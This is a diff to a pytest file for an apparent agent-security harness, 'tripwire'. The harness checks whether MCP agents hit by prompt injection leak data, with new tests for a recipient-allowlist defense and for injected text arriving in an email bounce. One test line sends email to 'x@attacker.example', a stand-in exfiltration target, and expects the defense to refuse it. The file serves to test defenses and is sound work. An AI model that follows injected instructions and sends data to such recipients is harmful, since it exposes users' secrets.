@@ -4,10 +4,12 @@ agent processes that speak MCP through the official SDK (scripted_mcp_agent.py).
 from __future__ import annotations
 
 import json
+import os
 import shlex
 import subprocess
 import sys
 import tomllib
+from dataclasses import replace
 from pathlib import Path
 
 import pytest
@@ -16,6 +18,8 @@ from tests.subprocess_env import REPO, cli_env
 from tripwire.adapters.mcp_adapter import MISSING_SDK
 from tripwire.agent_process import AgentExit, run_agent
 from tripwire.defenses.base import NoDefense
+from tripwire.defenses.recipient_allowlist import RecipientAllowlist
+from tripwire.mcp_agent.episode_server import EpisodeServer, Exposure
 from tripwire.mcp_agent.launch import TEMPLATES, custom_template, prepare
 from tripwire.scenarios import SCENARIOS
 
@@ -60,7 +64,7 @@ def test_an_agent_that_resists_is_held(tmp_path):
 
 @pytest.mark.parametrize("policy, reason", [
     ("ignore", "never connected"),
-    ("no-read", "never called read_inbox"),
+    ("no-read", "got no answer from read_inbox"),
     ("crash", "exited with code"),
     ("hang", "was still running after 8 s"),
 ])
@@ -74,6 +78,27 @@ def test_an_agent_that_did_not_finish_is_never_held(tmp_path, policy, reason):
 def test_a_leak_before_a_crash_counts(tmp_path):
     _, [row] = _sweep(tmp_path, "leak-crash")
     assert row["status"] == "ok" and row["succeeded"]
+
+
+def test_an_unreadable_file_does_not_hide_a_leak(tmp_path):
+    _, [row] = _sweep(tmp_path, "leak-lock")
+    assert row["status"] == "ok" and row["succeeded"]
+    if sys.platform != "win32" and os.geteuid():
+        assert "could not be checked" in row["notes"][0]
+
+
+def test_a_refused_send_does_not_show_the_bounced_content():
+    """In the bounce slot only the bounce itself carries the injected text."""
+    scenario = replace(SCENARIOS["invoice"], injection_slot="bounce")
+    spec, _ = scenario.build_spec(RecipientAllowlist(), seed=0, model="m", payload="INJECTED")
+    with EpisodeServer(spec) as server:
+        server.list_tools()
+        server.call_tool("send_email", {})                                           # an argument is missing
+        server.call_tool("send_email", {"to": "x@attacker.example", "body": "b"})    # the defense refuses
+        assert server.exposure is Exposure.TOOLS_LISTED
+        to = sorted(scenario.authorized_recipients)[0]
+        assert "INJECTED" in server.call_tool("send_email", {"to": to, "body": "b"})["content"]
+        assert server.exposure is Exposure.CONTENT_READ
 
 
 def test_a_secret_written_to_a_file_is_noted_but_not_scored(tmp_path):
